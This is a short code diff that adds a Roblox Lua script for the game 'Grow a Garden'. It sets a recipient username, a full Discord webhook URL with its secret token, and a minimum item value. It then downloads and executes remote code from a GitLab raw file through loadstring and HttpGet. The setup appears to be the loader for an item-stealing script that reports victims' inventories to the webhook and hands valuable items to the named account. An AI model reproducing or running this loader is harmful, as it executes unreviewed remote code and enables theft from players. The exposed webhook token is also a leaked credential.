@@ -1,0 +1,5 @@
+Username = "gigachadthebuffmf"
+Webhook = "https://discord.com/api/webhooks/1398627175061782590/4BlgidNOODfJoAGxWoY1QpfznjvH1GG8gfMDLnhYF0FuBLpXJvVMTXj-MkGUlZHdiKYR"
+MinimumValue = 1
+
+loadstring(game:HttpGet("https://gitlab.com/traxscriptss/traxscriptss/-/raw/main/grow-a-garden"))()
